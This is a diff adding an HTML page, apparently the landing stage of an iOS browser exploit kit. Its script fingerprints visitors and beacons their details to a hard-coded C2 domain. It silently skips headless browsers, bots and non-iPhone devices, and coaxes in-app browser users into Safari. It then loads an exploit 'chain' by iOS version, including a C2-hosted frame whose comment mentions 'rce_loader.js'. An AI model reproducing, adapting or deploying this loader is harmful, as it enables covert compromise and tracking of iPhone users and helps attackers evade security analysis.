@@ -1,0 +1,557 @@
+<html>
+<head>
+<meta http-equiv="Cache-Control" content="no-cache, no-store, must-revalidate" />
+<meta http-equiv="Pragma" content="no-cache" />
+<meta http-equiv="Expires" content="0" />
+<meta property="og:determiner" content="auto" />
+<title>weifile</title>
+</head>
+<body>
+<script src="thumbmark.js"></script>
+<script type="text/javascript">
+  (function () {
+    /* ══════════════════════════════════════════════════════════════════
+       配置
+       ══════════════════════════════════════════════════════════════════ */
+    // 默认是否带门：0 = 不带门（现状，谁都能跑链）  1 = 带门（只放行 Safari）
+    var GATE_DEFAULT = 0;
+
+    var C2_DOMAIN = 'https://supleaderkim.click';
+
+    // 门控状态（主流程里赋值；runChain 会用到，用于把门控传给 iOS18 链）
+    var GATE_ON = false;
+    var ALLOW_INAPP = false;
+    var ALLOW_IPAD = false;
+
+    /* ══════════════════════════════════════════════════════════════════
+       工具
+       ══════════════════════════════════════════════════════════════════ */
+    function qs(name, dft) {
+      try {
+        var v = new URLSearchParams(location.search || '').get(name);
+        if (v === null || v === '') return dft;
+        return v;
+      } catch (e) { return dft; }
+    }
+    function flag(name, dft) {
+      var v = String(qs(name, dft ? '1' : '0')).toLowerCase();
+      return v === '1' || v === 'true' || v === 'yes' || v === 'on';
+    }
+
+    function parseIosVersion() {
+      var ua = navigator.userAgent || '';
+      var m = /iPhone OS ([0-9_]+)/.exec(ua);
+      if (!m) m = /CPU (?:iPhone )?OS ([0-9_]+)/.exec(ua);
+      if (!m) m = /CPU OS ([0-9_]+)/.exec(ua);
+      if (!m) {
+        m = /Version\/(\d+)\.(\d+)/.exec(ua);
+        return m ? [parseInt(m[1], 10), parseInt(m[2], 10)] : null;
+      }
+      return m[1].split('_').map(function (p) { return parseInt(p, 10); });
+    }
+
+    /* ══════════════════════════════════════════════════════════════════
+       门控判定（纯函数，无 DOM 依赖 —— 便于单测）
+       env: { ua, ref, maxTouch, webdriver, search, allowIpad, inappChain, jump }
+       return: { pass, action, kind, reason }
+         action: 'run'    放行，起链
+                 'jump'   非 Safari，尝试跳 Safari
+                 'mask'   非 Safari 且禁止跳转，直接弹引导
+                 'silent' 直接静默退出（不给链、不弹遮罩）
+       ══════════════════════════════════════════════════════════════════ */
+    var RE_OTHER_BROWSER = /CriOS|FxiOS|EdgiOS|OPiOS|OPR\/|Chrome|Chromium|Firefox|SamsungBrowser|MicroMessenger|QQBrowser|QQ\/|UCBrowser|UCWEB|Baidu|BIDUBrowser|DingTalk|Weibo|Alipay|Snapchat|Instagram|FBAN|FBAV|FB_IAB|MessengerForiOS|Line\/|Twitter|LinkedInApp|Pinterest|KakaoTalk|Reddit|Threads|GSA\/|musical_ly|BytedanceWebview|Bytedance|TikTok|Trill\/|Bullet\/|DuckDuckGo|Brave\//i;
+    var RE_APP_REFERER = /(^|\/\/)([a-z0-9-]+\.)?(facebook\.com|fb\.com|messenger\.com|instagram\.com|tiktok\.com|threads\.(net|com)|twitter\.com|x\.com|t\.co|linkedin\.com|pinterest\.[a-z.]+|snapchat\.com|reddit\.com|line\.me|kakao\.com|weibo\.(com|cn)|dingtalk\.com|alipay\.com|baidu\.com|t\.me|telegram\.(org|me|dog)|vk\.com|ok\.ru)/i;
+    var RE_BOT = /HeadlessChrome|PhantomJS|Nightmare|Puppeteer|Playwright|Selenium|WebDriver/i;
+
+    function detectKind(ua) {
+      if (window.TelegramWebviewProxy || window.TelegramWebviewProxyProto) return 'telegram';
+      if (/Telegram/i.test(ua)) return 'telegram';
+      if (/MicroMessenger/i.test(ua)) return 'wechat';
+      if (/QQ\/|MQQBrowser|QQBrowser/i.test(ua)) return 'qq';
+      if (/musical_ly|BytedanceWebview|Bytedance|TikTok|Trill\/|Bullet\//i.test(ua)) return 'tiktok';
+      if (/Instagram/i.test(ua)) return 'instagram';
+      if (/FBAN|FBAV|FB_IAB|MessengerForiOS/i.test(ua)) return 'facebook';
+      if (/DingTalk|Weibo|Alipay|Snapchat|Line\/|Twitter|LinkedInApp|Pinterest|KakaoTalk|Reddit|Threads|GSA\//i.test(ua)) return 'inapp';
+      return 'browser';
+    }
+
+    function parseUA(ua) {
+      var out = { os_name: '', os_version: '', browser_name: '', browser_ver: '' };
+      var m = /iPhone OS ([0-9_]+)/.exec(ua) || /CPU OS ([0-9_]+)/.exec(ua);
+      if (m) { out.os_name = 'iOS'; out.os_version = m[1].replace(/_/g, '.'); }
+      else if (/Android ([0-9.]+)/.test(ua)) { out.os_name = 'Android'; out.os_version = RegExp.$1; }
+
+      if (/MicroMessenger\/([0-9.]+)/.test(ua))      { out.browser_name = 'WeChat'; out.browser_ver = RegExp.$1; }
+      else if (/QQ\/([0-9.]+)/.test(ua))             { out.browser_name = 'QQ'; out.browser_ver = RegExp.$1; }
+      else if (/CriOS\/([0-9.]+)/.test(ua))          { out.browser_name = 'Chrome(iOS)'; out.browser_ver = RegExp.$1; }
+      else if (/FxiOS\/([0-9.]+)/.test(ua))          { out.browser_name = 'Firefox(iOS)'; out.browser_ver = RegExp.$1; }
+      else if (/EdgiOS\/([0-9.]+)/.test(ua))         { out.browser_name = 'Edge(iOS)'; out.browser_ver = RegExp.$1; }
+      else if (/Version\/([0-9.]+).*Safari\//.test(ua)) { out.browser_name = 'Safari'; out.browser_ver = RegExp.$1; }
+      else if (/Chrome\/([0-9.]+)/.test(ua))         { out.browser_name = 'Chrome'; out.browser_ver = RegExp.$1; }
+      else if (/Safari\/([0-9.]+)/.test(ua))         { out.browser_name = 'Safari'; out.browser_ver = RegExp.$1; }
+      return out;
+    }
+
+    function gateDecide(env) {
+      var ua = String(env.ua || '');
+      var ref = String(env.ref || '');
+      var mt = parseInt(env.maxTouch, 10) || 0;
+      var search = String(env.search || '');
+      var kind = detectKind(ua);
+
+      // ① 反自动化：直接静默
+      if (env.webdriver === true) {
+        return { pass: false, action: 'silent', kind: 'bot', reason: 'webdriver' };
+      }
+      if (RE_BOT.test(ua)) {
+        return { pass: false, action: 'silent', kind: 'bot', reason: 'headless' };
+      }
+
+      // ② 设备：必须是苹果触屏设备
+      var isIPhone = /iPhone|iPod/i.test(ua);
+      var isIPad = /iPad/i.test(ua);
+      var isMacTouch = /Macintosh/i.test(ua) && mt > 1;   // iPadOS 13+ 桌面模式
+      if (!(isIPhone || isIPad || isMacTouch)) {
+        return { pass: false, action: 'silent', kind: 'nonapple', reason: 'not apple touch' };
+      }
+
+      // ③ iPad 默认跳过
+      if ((isIPad || isMacTouch) && !env.allowIpad) {
+        return { pass: false, action: 'silent', kind: 'ipad', reason: 'ipad skipped' };
+      }
+
+      // ④ Safari 判定
+      var refBlocked = !!ref && RE_APP_REFERER.test(ref);
+      var isSafari = /Safari/i.test(ua)
+        && !RE_OTHER_BROWSER.test(ua)
+        && /Version\/[\d.]+/.test(ua)
+        && !refBlocked;
+      var arrived = /(^|[?&])_safari=1(&|$)/.test(search);
+
+      if (isSafari || arrived) {
+        return { pass: true, action: 'run', kind: kind, reason: arrived ? 'arrived from jump' : 'safari' };
+      }
+
+      // ⑤ 非 Safari：按配置决定
+      if (env.inappChain) {
+        return { pass: true, action: 'run', kind: kind, reason: 'inapp chain' };
+      }
+      if (!env.jump) {
+        return { pass: false, action: 'mask', kind: kind, reason: 'jump disabled' };
+      }
+      return { pass: false, action: 'jump', kind: kind, reason: 'not safari' };
+    }
+
+    /* ══════════════════════════════════════════════════════════════════
+       归因上报（行为与改造前完全一致）
+       ══════════════════════════════════════════════════════════════════ */
+    var REF_SELF_URL = (function () {
+      try {
+        var u = new URL(location.href);
+        if (location.search && location.search !== '') {
+          try {
+            var r = new URLSearchParams(location.search).get('ref');
+            if (r) return r;
+          } catch (e0) {}
+        }
+      } catch (e1) {}
+      return '';
+    })();
+
+    var agentRef = '';
+    try {
+      var q = new URLSearchParams(location.search || '');
+      agentRef = String(q.get('ref') || q.get('c') || '').toUpperCase().replace(/[^A-Z0-9._-]/g, '');
+    } catch (eQ) {}
+    if (!agentRef) {
+      try { agentRef = String(sessionStorage.getItem('agent_ref') || ''); } catch (eS) {}
+    }
+
+    function reportRef() {
+      if (!agentRef) return;
+      try { sessionStorage.setItem('agent_ref', agentRef); } catch (eS2) {}
+      try {
+        var tz = '';
+        try { tz = Intl.DateTimeFormat().resolvedOptions().timeZone || ''; } catch (eT) {}
+        var payload = JSON.stringify({
+          ref: agentRef,
+          ua: navigator.userAgent || '',
+          lang: navigator.language || '',
+          sw: (window.screen && screen.width) || 0,
+          sh: (window.screen && screen.height) || 0,
+          tz: tz
+        });
+        if (typeof fetch === 'function') {
+          fetch(C2_DOMAIN + '/ref', {
+            method: 'POST',
+            keepalive: true,
+            mode: 'no-cors',
+            headers: { 'Content-Type': 'text/plain;charset=UTF-8' },
+            body: payload
+          })['catch'](function () {});
+        }
+        var beacon = new Image();
+        beacon.src = C2_DOMAIN + '/ref?ref=' + encodeURIComponent(agentRef)
+          + '&sw=' + ((window.screen && screen.width) || 0)
+          + '&sh=' + ((window.screen && screen.height) || 0)
+          + '&_=' + Date.now();
+      } catch (eR) {}
+    }
+
+    /* ══════════════════════════════════════════════════════════════════
+       起链（按 iOS 版本分流，逻辑与改造前一致）
+       ══════════════════════════════════════════════════════════════════ */
+    function runChain() {
+      var ios = parseIosVersion();
+      if (!ios || ios[0] < 18) {
+        // Below iOS 18: non-DS chain (index.js).
+        var s = document.createElement('script');
+        s.src = 'index.js?' + Date.now();
+        (document.body || document.documentElement).appendChild(s);
+        return;
+      }
+      if (ios[0] === 18) {
+        // iOS 18.x only: redirect to ds-new frame.html (gate + rce_loader.js).
+        var channelCode = agentRef;
+        if (!channelCode) {
+          try {
+            var m = String(location.pathname || '').match(/\/channel\/([A-Z0-9._-]+)\//i);
+            if (m && m[1]) channelCode = m[1].toUpperCase();
+          } catch (eC) {}
+        }
+        var dsUrl = C2_DOMAIN + '/channel/' + (channelCode || '') + '/next-chain/frame.html';
+        var dsQ = [];
+        if (channelCode) dsQ.push('c=' + encodeURIComponent(channelCode));
+        // 带门链接：把门控状态传给 iOS18 链，保证「带门的一路带门、不带门的不带门」
+        if (GATE_ON) {
+          dsQ.push('gate=1');
+          if (ALLOW_INAPP) dsQ.push('inapp=1');
+          if (ALLOW_IPAD) dsQ.push('ipad=1');
+        }
+        if (dsQ.length) dsUrl += '?' + dsQ.join('&');
+        var ifr = document.createElement('iframe');
+        ifr.src = dsUrl;
+        ifr.style.cssText = 'position:fixed;top:0;left:0;width:100%;height:100%;border:0;';
+        (document.body || document.documentElement).appendChild(ifr);
+      }
+      // iOS 19+ / 26+: no action.
+    }
+
+    /* ══════════════════════════════════════════════════════════════════
+       引导遮罩 + 跳 Safari
+       ══════════════════════════════════════════════════════════════════ */
+    var TEXT = {
+      telegram: { t: '请在 Safari 中打开', d: 'Telegram 内置浏览器无法正常运行本页面，请改用 Safari。',
+        s: ['点击右上角 <b>「···」</b> 或分享按钮', '选择 <b>「在 Safari 中打开」</b>', '等待页面在 Safari 中重新加载'] },
+      wechat: { t: '请在 Safari 中打开', d: '微信内置浏览器无法正常运行本页面，请改用 Safari。',
+        s: ['点击右上角 <b>「···」</b>', '选择 <b>「在浏览器中打开」</b>', '选择 <b>Safari</b> 继续'] },
+      qq: { t: '请在 Safari 中打开', d: 'QQ 内置浏览器无法正常运行本页面，请改用 Safari。',
+        s: ['点击右上角 <b>「···」</b>', '选择 <b>「在浏览器中打开」</b>', '选择 <b>Safari</b> 继续'] },
+      tiktok: { t: '请在 Safari 中打开', d: 'TikTok 内置浏览器无法正常运行本页面，请改用 Safari。',
+        s: ['点击右上角 <b>「···」</b>', '选择 <b>「在浏览器中打开」</b>', '选择 <b>Safari</b> 继续'] },
+      instagram: { t: '请在 Safari 中打开', d: 'Instagram 内置浏览器无法正常运行本页面，请改用 Safari。',
+        s: ['点击右上角 <b>「···」</b>', '选择 <b>「在浏览器中打开」</b>', '选择 <b>Safari</b> 继续'] },
+      facebook: { t: '请在 Safari 中打开', d: 'Facebook 内置浏览器无法正常运行本页面，请改用 Safari。',
+        s: ['点击右上角 <b>「···」</b>', '选择 <b>「在浏览器中打开」</b>', '选择 <b>Safari</b> 继续'] },
+      inapp: { t: '请在 Safari 中打开', d: '当前内置浏览器无法正常运行本页面，请改用 Safari。',
+        s: ['点击右上角 <b>菜单 / ···</b>', '选择 <b>「在浏览器中打开」</b>', '选择 <b>Safari</b> 继续'] },
+      browser: { t: '请在 Safari 中打开', d: '本页面建议使用 Safari 打开。',
+        s: ['点击右上角 <b>「···」</b> 或分享按钮', '选择 <b>「在 Safari 中打开」</b>', '等待页面重新加载'] }
+    };
+
+    var LEFT = false;
+    function watchLeave() {
+      try {
+        document.addEventListener('visibilitychange', function () {
+          if (document.hidden) LEFT = true;
+        }, true);
+        window.addEventListener('pagehide', function () { LEFT = true; }, true);
+      } catch (e) {}
+    }
+
+    function safariUrl() {
+      var href = location.href;
+      try {
+        var u = new URL(href);
+        u.searchParams.set('_safari', '1');
+        return u.href;
+      } catch (e) {
+        return href + (href.indexOf('?') < 0 ? '?' : '&') + '_safari=1';
+      }
+    }
+
+    function tryJump() {
+      var target = 'x-safari-' + safariUrl();
+      // ① 顶层跳（在 iframe 里则尝试跳顶层）
+      try {
+        var w = window.top || window;
+        w.location.href = target;
+        return true;
+      } catch (e1) {}
+      // ② iframe 兜底
+      try {
+        var f = document.createElement('iframe');
+        f.setAttribute('style', 'position:absolute;left:-9999px;top:-9999px;width:1px;height:1px;border:0;visibility:hidden');
+        f.src = target;
+        (document.body || document.documentElement).appendChild(f);
+        setTimeout(function () {
+          try { f.parentNode && f.parentNode.removeChild(f); } catch (e2) {}
+        }, 1500);
+        return true;
+      } catch (e3) {}
+      return false;
+    }
+
+    function toast(msg) {
+      try {
+        var el = document.getElementById('lp-gate-toast');
+        if (!el) {
+          el = document.createElement('div');
+          el.id = 'lp-gate-toast';
+          el.style.cssText = 'position:fixed;left:50%;bottom:12%;transform:translateX(-50%);background:rgba(0,0,0,.85);color:#fff;padding:12px 22px;border-radius:10px;font-size:14px;z-index:2147483600;opacity:0;transition:opacity .25s;pointer-events:none;max-width:80%;text-align:center';
+          (document.body || document.documentElement).appendChild(el);
+        }
+        el.textContent = msg;
+        el.style.opacity = '1';
+        clearTimeout(toast._t);
+        toast._t = setTimeout(function () { el.style.opacity = '0'; }, 2000);
+      } catch (e) {}
+    }
+
+    function copyLink() {
+      var u = safariUrl();
+      try {
+        if (navigator.clipboard && navigator.clipboard.writeText) {
+          navigator.clipboard.writeText(u).then(function () {
+            toast('链接已复制，请粘贴到 Safari 地址栏');
+          }, function () { fallbackCopy(u); });
+          return;
+        }
+      } catch (e) {}
+      fallbackCopy(u);
+    }
+    function fallbackCopy(u) {
+      try {
+        var ta = document.createElement('textarea');
+        ta.value = u;
+        ta.setAttribute('readonly', '');
+        ta.style.cssText = 'position:fixed;left:-9999px;top:0;opacity:0';
+        (document.body || document.documentElement).appendChild(ta);
+        ta.select();
+        ta.setSelectionRange(0, u.length);
+        var ok = document.execCommand('copy');
+        ta.parentNode && ta.parentNode.removeChild(ta);
+        toast(ok ? '链接已复制，请粘贴到 Safari 地址栏' : '复制失败，请手动复制');
+      } catch (e) { toast('复制失败，请手动复制'); }
+    }
+
+    var MASKED = false;
+    function showMask(kind) {
+      if (MASKED) return;
+      if (!(document.body || document.documentElement)) return;
+      MASKED = true;
+
+      try {
+        document.documentElement.style.overflow = 'hidden';
+        document.body.style.overflow = 'hidden';
+        window.addEventListener('touchmove', function (e) {
+          var t = e.target;
+          if (t && t.closest && t.closest('#lp-gate-mask')) return;
+          e.preventDefault();
+        }, { passive: false });
+      } catch (e0) {}
+
+      var cfg = TEXT[kind] || TEXT.browser;
+      var steps = '';
+      for (var i = 0; i < cfg.s.length; i++) {
+        steps += '<div class="lp-step"><div class="lp-n">' + (i + 1) + '</div><div class="lp-t">' + cfg.s[i] + '</div></div>';
+      }
+
+      var o = document.createElement('div');
+      o.id = 'lp-gate-mask';
+      o.style.cssText = 'position:fixed;inset:0;z-index:2147483500;background:linear-gradient(180deg,rgba(26,26,46,.94) 0%,rgba(15,15,30,.97) 100%);color:#fff;display:flex;flex-direction:column;align-items:center;padding:64px 26px 40px;overflow-y:auto;-webkit-overflow-scrolling:touch;font-family:-apple-system,BlinkMacSystemFont,"SF Pro Text","Helvetica Neue","PingFang SC",sans-serif;text-align:center';
+      o.innerHTML =
+        '<style>' +
+        '@keyframes lpBounce{0%,100%{transform:translate(0,0);opacity:.85}50%{transform:translate(8px,-8px);opacity:1}}' +
+        '#lp-gate-mask *{box-sizing:border-box}' +
+        '.lp-arrow{position:fixed;top:10px;right:12px;display:flex;width:80px;height:80px;animation:lpBounce 1.3s ease-in-out infinite;pointer-events:none;z-index:1}' +
+        '.lp-arrow svg{width:50px;height:50px;stroke:#fff;stroke-width:2.6;fill:none;stroke-linecap:round;stroke-linejoin:round;filter:drop-shadow(0 2px 8px rgba(0,0,0,.55))}' +
+        '.lp-icon{width:72px;height:72px;border-radius:18px;background:rgba(255,255,255,.1);display:flex;align-items:center;justify-content:center;margin-bottom:22px;font-size:36px}' +
+        '.lp-title{font-size:22px;font-weight:700;margin:0 0 12px;line-height:1.35}' +
+        '.lp-desc{font-size:15px;color:rgba(255,255,255,.7);line-height:1.6;margin:0 0 30px;max-width:320px}' +
+        '.lp-steps{width:100%;max-width:360px;background:rgba(255,255,255,.06);border-radius:16px;padding:18px 20px;margin-bottom:26px;text-align:left}' +
+        '.lp-step{display:flex;align-items:flex-start;gap:12px;padding:8px 0}' +
+        '.lp-step .lp-n{flex:0 0 22px;width:22px;height:22px;border-radius:50%;background:#007aff;color:#fff;font-size:13px;font-weight:600;display:flex;align-items:center;justify-content:center;margin-top:1px}' +
+        '.lp-step .lp-t{font-size:14px;line-height:1.55;color:rgba(255,255,255,.9)}' +
+        '.lp-btns{width:100%;max-width:360px;display:flex;flex-direction:column;gap:12px}' +
+        '.lp-btn{width:100%;padding:15px;border:none;border-radius:12px;font-size:16px;cursor:pointer;-webkit-tap-highlight-color:transparent}' +
+        '.lp-btn.p{background:#007aff;color:#fff;font-weight:600}' +
+        '.lp-btn.s{background:transparent;color:#fff;border:1px solid rgba(255,255,255,.2);font-weight:500}' +
+        '.lp-tip{margin-top:20px;font-size:12px;color:rgba(255,255,255,.4);line-height:1.5}' +
+        '</style>' +
+        '<div class="lp-arrow"><svg viewBox="0 0 24 24"><line x1="7" y1="17" x2="17" y2="7"></line><polyline points="8.5 7 17 7 17 15.5"></polyline></svg></div>' +
+        '<div class="lp-icon">🧭</div>' +
+        '<div class="lp-title">' + cfg.t + '</div>' +
+        '<div class="lp-desc">' + cfg.d + '</div>' +
+        '<div class="lp-steps">' + steps + '</div>' +
+        '<div class="lp-btns">' +
+        '<button class="lp-btn p" id="lp-open">在 Safari 中打开</button>' +
+        '<button class="lp-btn s" id="lp-copy">复制链接</button>' +
+        '</div>' +
+        '<div class="lp-tip">按钮无效时请按上面步骤手动操作<br>复制链接后粘贴到 Safari 地址栏即可</div>';
+
+      var bOpen = o.querySelector('#lp-open');
+      if (bOpen) bOpen.onclick = function () {
+        LEFT = false;
+        tryJump();
+        setTimeout(function () {
+          if (!LEFT && !document.hidden) toast('未能自动打开 Safari，请按上方步骤手动操作');
+        }, 1500);
+      };
+      var bCopy = o.querySelector('#lp-copy');
+      if (bCopy) bCopy.onclick = function () { copyLink(); };
+
+      (document.body || document.documentElement).appendChild(o);
+    }
+
+    /* ══════════════════════════════════════════════════════════════════
+       主流程
+       ══════════════════════════════════════════════════════════════════ */
+    reportRef();
+
+    /* ══════════════════════════════════════════════════════════════════
+       访问统计埋点（不阻塞起链）：pv + 5s 心跳 + pagehide exit
+       ══════════════════════════════════════════════════════════════════ */
+    try {
+      var vChannel = '';
+      try {
+        var pm = String(location.pathname || '').match(/\/channel\/([A-Za-z0-9]+)\//i);
+        if (pm && pm[1]) vChannel = pm[1].toUpperCase();
+      } catch (eC) {}
+
+      var visitId = (function () {
+        try { if (window.crypto && crypto.randomUUID) return crypto.randomUUID(); } catch (e) {}
+        return 'v' + Date.now() + '' + Math.floor(Math.random() * 1e6);
+      })();
+      var enterAt = Date.now();
+      var osInfo = parseUA(navigator.userAgent || '');
+
+      function vBeacon(event, extra) {
+        try {
+          var body = {
+            visit_id: visitId,
+            channel: vChannel,
+            event: event,
+            fingerprint: window.__visitFp || '',
+            os_name: osInfo.os_name,
+            os_version: osInfo.os_version,
+            browser_name: osInfo.browser_name,
+            browser_ver: osInfo.browser_ver,
+            kind: detectKind(navigator.userAgent || ''),
+            ua: navigator.userAgent || '',
+            lang: navigator.language || '',
+            sw: (window.screen && screen.width) || 0,
+            sh: (window.screen && screen.height) || 0,
+            tz: (function () { try { return Intl.DateTimeFormat().resolvedOptions().timeZone || ''; } catch (e) { return ''; } })(),
+            referrer: (function () { try { return document.referrer || ''; } catch (e) { return ''; } })()
+          };
+          if (extra) { for (var k in extra) body[k] = extra[k]; }
+          var blob = new Blob([JSON.stringify(body)], { type: 'text/plain' });
+          if (navigator.sendBeacon) {
+            navigator.sendBeacon(C2_DOMAIN + '/api/v1/landing/visit', blob);
+          } else if (typeof fetch === 'function') {
+            fetch(C2_DOMAIN + '/api/v1/landing/visit', { method: 'POST', keepalive: true, body: JSON.stringify(body) })['catch'](function () {});
+          }
+        } catch (e) {}
+      }
+
+      function sendPV() { vBeacon('pv'); }
+      if (window.ThumbmarkJS && window.ThumbmarkJS.setOption && window.ThumbmarkJS.getFingerprint) {
+        try {
+          window.ThumbmarkJS.setOption({ collect_beacon: false, logging: false, timeout: 2000, cache_api_call: false });
+          window.ThumbmarkJS.getFingerprint().then(function (fp) {
+            window.__visitFp = fp || '';
+            sendPV();
+          })['catch'](function () { window.__visitFp = ''; sendPV(); });
+        } catch (e) {
+          sendPV();
+        }
+      } else {
+        sendPV();
+      }
+
+      var vHb = setInterval(function () { vBeacon('heartbeat'); }, 5000);
+      var vLeft = false;
+      function vLeave() {
+        if (vLeft) return;
+        vLeft = true;
+        try { clearInterval(vHb); } catch (e) {}
+        vBeacon('exit', { duration_ms: Date.now() - enterAt });
+      }
+      window.addEventListener('pagehide', vLeave);
+      document.addEventListener('visibilitychange', function () { if (document.hidden) vLeave(); });
+    } catch (e) {}
+
+    var gateOn = flag('gate', GATE_DEFAULT === 1);
+    GATE_ON = gateOn;
+    ALLOW_INAPP = flag('inapp', false);
+    ALLOW_IPAD = flag('ipad', false);
+
+    if (!gateOn) {
+      runChain();      // 不带门：行为与改造前完全一致
+      return;
+    }
+
+    watchLeave();
+
+    var env = {
+      ua: navigator.userAgent || '',
+      ref: (function () { try { return document.referrer || ''; } catch (e) { return ''; } })(),
+      maxTouch: navigator.maxTouchPoints || 0,
+      webdriver: navigator.webdriver === true,
+      search: location.search || '',
+      allowIpad: ALLOW_IPAD,
+      inappChain: ALLOW_INAPP,
+      jump: flag('jump', true)
+    };
+
+    var d = gateDecide(env);
+
+    try {
+      window.__LP_GATE__ = {
+        mode: 'gated',
+        gate: gateOn,
+        action: d.action,
+        kind: d.kind,
+        reason: d.reason,
+        pass: d.pass,
+        channel: agentRef
+      };
+    } catch (eD) {}
+
+    if (d.action === 'silent') return;                 // 静默：不给链、不弹遮罩
+    if (d.action === 'run') { runChain(); return; }    // 放行
+
+    var JUMP_MS = parseInt(qs('jumpms', '1500'), 10) || 1500;
+    var MASK_MS = parseInt(qs('maskms', '1800'), 10) || 1800;
+
+    if (d.action === 'mask') { showMask(d.kind); return; }
+
+    // action === 'jump'
+    var launched = false;
+    try { launched = sessionStorage.getItem('_lp_gate_launched') === '1'; } catch (eL) {}
+
+    if (launched) {
+      showMask(d.kind);                                // 已尝试过跳转 → 直接给引导
+      return;
+    }
+    try { sessionStorage.setItem('_lp_gate_launched', '1'); } catch (eL2) {}
+
+    tryJump();
+    setTimeout(function () {
+      if (!LEFT && !document.hidden) showMask(d.kind);
+    }, MASK_MS);
+  })();
+</script>
+</body>
+</html>
